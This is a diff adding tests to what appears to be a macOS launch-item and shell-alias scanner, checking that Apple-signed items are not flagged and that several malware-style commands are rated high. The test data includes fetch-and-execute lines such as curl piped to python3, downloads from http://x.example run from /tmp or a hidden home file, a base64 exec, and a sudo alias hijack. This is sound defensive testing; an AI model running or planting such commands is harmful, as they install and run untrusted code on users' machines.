@@ -109,3 +109,19 @@ test('review: alias sudo="sudo " and curl | python3 -m json.tool are normal', ()
   assert.deepEqual(S.shellFindings("alias sudo='sudo '\nalias sudo=\"sudo \"\nalias pj='curl -s localhost:3000/api | python3 -m json.tool'\n", 'f'), []);
   assert.equal(S.shellFindings("alias sudo='/tmp/.s/sudo'\ncurl -s http://x | python3\n", 'f').length, 2);
 });
+
+test('minor: an Apple-signed com.apple item outside /System is not called a fake', () => {
+  const base = { label: 'com.apple.something', file: '/Library/LaunchDaemons/com.apple.something.plist', command: '/usr/libexec/x', program: '/usr/libexec/x' };
+  assert.equal(S.judge(item({ ...base, signature: S.parseCodesign(CS_APPLE) })).level, null);
+  assert.equal(S.judge(item({ ...base, signature: S.parseCodesign(CS_DEV) })).level, 'high');
+});
+
+test('minor: more ways malware runs downloaded code', () => {
+  for (const cmd of [
+    `/usr/bin/python3 -c "import base64;exec(base64.b64decode('aW1wb3J0IG9z'))"`,
+    `/usr/bin/osascript -e 'do shell script "curl -s http://x.example/a -o /tmp/a; /tmp/a"'`,
+    `/bin/sh -c 'curl -s http://x.example/a -o ~/.a && chmod +x ~/.a && ~/.a'`,
+    `/bin/zsh -c "/tmp/.x/run --bg"`,
+  ]) assert.equal(S.judge(item({ command: cmd, program: S.programOf(cmd) })).level, 'high', cmd);
+  assert.equal(S.judge(item({ command: '/usr/bin/python3 -m http.server', program: '/usr/bin/python3' })).level, null);
+});
